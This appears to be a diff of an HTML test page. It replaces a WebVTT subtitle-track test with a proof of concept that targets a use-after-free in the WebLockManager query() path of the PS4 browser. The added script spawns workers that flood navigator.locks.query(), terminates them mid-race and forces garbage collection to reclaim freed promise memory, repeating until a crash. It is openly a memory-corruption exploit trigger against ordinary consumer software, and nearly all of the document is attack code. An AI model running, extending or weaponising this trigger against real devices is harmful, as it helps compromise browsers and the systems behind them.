@@ -1,73 +1,116 @@
 <!DOCTYPE html>
 <html>
-<body>
-<video id="v" controls muted width="640" height="480"></video>
-<pre id="log"></pre>
+<head>
+<meta charset="utf-8">
+<title>WebLockManager UAF - PS4 PoC</title>
 <script>
-function log(m) { document.getElementById('log').textContent += m + '\n'; }
-
-const v = document.getElementById('v');
-
-// --- Generic cue PRIMEIRO ---
-const genericTrack = v.addTextTrack('subtitles', 'Generic', 'pt');
-const frag = document.createDocumentFragment();
-const bg = document.createElement('span');
-bg.setAttribute('cuebackground', '');
-const cueEl = document.createElement('span');
-cueEl.setAttribute('cue', '');
-cueEl.textContent = 'CUE GENERICO VISIVEL';
-bg.appendChild(cueEl);
-frag.appendChild(bg);
-genericTrack.addCue(new TextTrackCue(0, 30, frag));
-genericTrack.mode = 'showing';
-log('generic: cues=' + genericTrack.cues.length);
-
-// Monitor generic
-genericTrack.addEventListener('cuechange', () => {
-    log('generic cuechange: active=' + genericTrack.activeCues.length);
-});
-
-// --- VTT track via <track> element ---
-const trackEl = document.createElement('track');
-trackEl.kind = 'subtitles';
-trackEl.src = 'resources/cues.vtt';
-trackEl.srclang = 'pt';
-v.appendChild(trackEl);
-
-// Monitora load/error do <track>
-trackEl.addEventListener('load', () => {
-    const vttTrack = trackEl.track;
-    log('VTT track LOAD OK: cues=' + vttTrack.cues.length);
-    vttTrack.mode = 'showing';
-    vttTrack.addEventListener('cuechange', () => {
-        log('VTT cuechange: active=' + vttTrack.activeCues.length);
-    });
-});
-trackEl.addEventListener('error', () => {
-    log('VTT track ERRO — WebVTT não suportado ou CORS falhou');
-});
-
-v.addEventListener('loadedmetadata', () => {
-    log('--- loadedmetadata ---');
-    log('tracks=' + v.textTracks.length);
-    for (let i = 0; i < v.textTracks.length; i++) {
-        const t = v.textTracks[i];
-        log('track['+i+'] kind='+t.kind+' mode='+t.mode+' cues='+(t.cues ? t.cues.length : 'null'));
+function gc() {
+    function gcRec(n) {
+        if (n < 1)
+            return {};
+        var temp = { i: "ab" + i + (i / 100000) };
+        temp += "foo";
+        gcRec(n - 1);
     }
-    v.play().catch(e => log('play: ' + e));
-});
+    for (var i = 0; i < 10000; i++)
+        gcRec(10);
+}
 
-// Checa estado dos cues a cada segundo
-setInterval(() => {
-    for (let i = 0; i < v.textTracks.length; i++) {
-        const t = v.textTracks[i];
-        if (t.activeCues && t.activeCues.length > 0)
-            log('['+v.currentTime.toFixed(1)+'s] track['+i+'] activeCues='+t.activeCues.length);
+// Versão mais agressiva de GC (opcional, use se a de cima não for suficiente)
+function forceGC() {
+    try {
+        if (typeof $vm !== 'undefined' && $vm.gc)
+            $vm.gc();
+    } catch(e) {}
+    gc();
+    // Alocações extras para pressionar o heap
+    var arr = [];
+    for (var i = 0; i < 5000; i++) {
+        arr.push(new Array(1000).fill("x" + i));
     }
-}, 1000);
+    arr = null;
+    gc();
+}
 
-v.addEventListener('error', () => log('VIDEO ERRO: ' + v.error.code));
-v.src = 'resources/test.mp4';
+const workerSrc = `
+self.onmessage = function(e) {
+    // Dispara várias queries rapidamente
+    for (let i = 0; i < 800; i++) {
+        try {
+            self.navigator.locks.query().then(() => {}).catch(() => {});
+        } catch(e) {}
+    }
+    self.postMessage("ready");
+    // Continua disparando enquanto o worker ainda existe
+    for (let i = 0; i < 800; i++) {
+        try {
+            self.navigator.locks.query().then(() => {}).catch(() => {});
+        } catch(e) {}
+    }
+};
+`;
+
+const blob = new Blob([workerSrc], { type: "text/javascript" });
+const url = URL.createObjectURL(blob);
+
+let iterations = 0;
+const MAX_ITERATIONS = 80;   // Ajuste conforme estabilidade do browser
+
+function log(msg) {
+    console.log(msg);
+    // Se quiser ver na tela
+    const el = document.getElementById("log");
+    if (el) el.textContent += msg + "\n";
+}
+
+function spawn() {
+    if (iterations++ > MAX_ITERATIONS) {
+        log("[*] Finished iterations. Check for crash / UAF.");
+        return;
+    }
+
+    let w = new Worker(url);
+
+    w.onmessage = function() {
+        // Termina o worker o mais rápido possível (janela da race)
+        w.terminate();
+        w = null;
+
+        // Força GC para tentar reutilizar a memória do DeferredPromise
+        forceGC();
+
+        // Pequeno delay e próxima iteração
+        setTimeout(spawn, 0);
+    };
+
+    w.onerror = function(e) {
+        log("[!] Worker error: " + e.message);
+        setTimeout(spawn, 10);
+    };
+
+    // Envia mensagem para o worker começar
+    try {
+        w.postMessage("start");
+    } catch(e) {
+        setTimeout(spawn, 10);
+    }
+}
+
+window.onload = function() {
+    log("[*] Starting WebLockManager UAF PoC (PS4)");
+    log("[*] navigator.locks available? " + !!navigator.locks);
+
+    if (!navigator.locks) {
+        log("[!] navigator.locks NÃO está disponível neste browser.");
+        return;
+    }
+
+    spawn();
+};
 </script>
+</head>
+<body>
+<h3>WebLockManager query() UAF - PS4</h3>
+<pre id="log"></pre>
 </body>
 </html>
